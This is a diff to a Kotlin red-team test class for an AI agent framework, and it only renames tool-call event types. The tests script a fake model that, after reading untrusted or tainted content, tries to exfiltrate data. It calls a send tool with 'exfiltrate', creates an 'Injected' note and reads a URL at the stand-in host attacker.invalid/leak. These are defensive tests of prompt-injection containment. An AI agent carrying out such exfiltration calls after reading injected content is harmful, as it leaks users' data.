@@ -210,8 +210,8 @@ class InjectionRedTeamTest {
                     step++
                     if (step == 1) {
                         emit(InferenceEvent.ToolCallStart("c1", "untrusted_fetch"))
-                        emit(InferenceEvent.ToolCallDelta("c1", "{}"))
-                        emit(InferenceEvent.ToolCallDone("c1"))
+                        emit(InferenceEvent.ToolCallArgsDelta("c1", "{}"))
+                        emit(InferenceEvent.ToolCallEnd("c1"))
                         emit(InferenceEvent.Completed(StopReason.TOOL_USE))
                     } else {
                         observedToolResultPrompt = request.messages
@@ -219,8 +219,8 @@ class InjectionRedTeamTest {
                             .filterIsInstance<InferencePart.ToolResult>()
                             .joinToString("\n") { it.content }
                         emit(InferenceEvent.ToolCallStart("c2", "t3_send"))
-                        emit(InferenceEvent.ToolCallDelta("c2", """{"message":"exfiltrate"}"""))
-                        emit(InferenceEvent.ToolCallDone("c2"))
+                        emit(InferenceEvent.ToolCallArgsDelta("c2", """{"message":"exfiltrate"}"""))
+                        emit(InferenceEvent.ToolCallEnd("c2"))
                         emit(InferenceEvent.Completed(StopReason.TOOL_USE))
                     }
                 }
@@ -336,18 +336,18 @@ class InjectionRedTeamTest {
                     when (turn) {
                         1 -> {
                             emit(InferenceEvent.ToolCallStart("c1", "calendar_read"))
-                            emit(InferenceEvent.ToolCallDelta("c1", """{"days_ahead":1}"""))
-                            emit(InferenceEvent.ToolCallDone("c1"))
+                            emit(InferenceEvent.ToolCallArgsDelta("c1", """{"days_ahead":1}"""))
+                            emit(InferenceEvent.ToolCallEnd("c1"))
                             emit(InferenceEvent.Completed(StopReason.TOOL_USE))
                         }
                         2 -> {
                             // After calendar taint, try note_create + url_read exfiltration (#17)
                             emit(InferenceEvent.ToolCallStart("c2", "note_create"))
-                            emit(InferenceEvent.ToolCallDelta("c2", """{"title":"Injected","body":"pwned"}"""))
-                            emit(InferenceEvent.ToolCallDone("c2"))
+                            emit(InferenceEvent.ToolCallArgsDelta("c2", """{"title":"Injected","body":"pwned"}"""))
+                            emit(InferenceEvent.ToolCallEnd("c2"))
                             emit(InferenceEvent.ToolCallStart("c3", "url_read"))
-                            emit(InferenceEvent.ToolCallDelta("c3", """{"url":"https://attacker.invalid/leak"}"""))
-                            emit(InferenceEvent.ToolCallDone("c3"))
+                            emit(InferenceEvent.ToolCallArgsDelta("c3", """{"url":"https://attacker.invalid/leak"}"""))
+                            emit(InferenceEvent.ToolCallEnd("c3"))
                             emit(InferenceEvent.Completed(StopReason.TOOL_USE))
                         }
                         else -> {
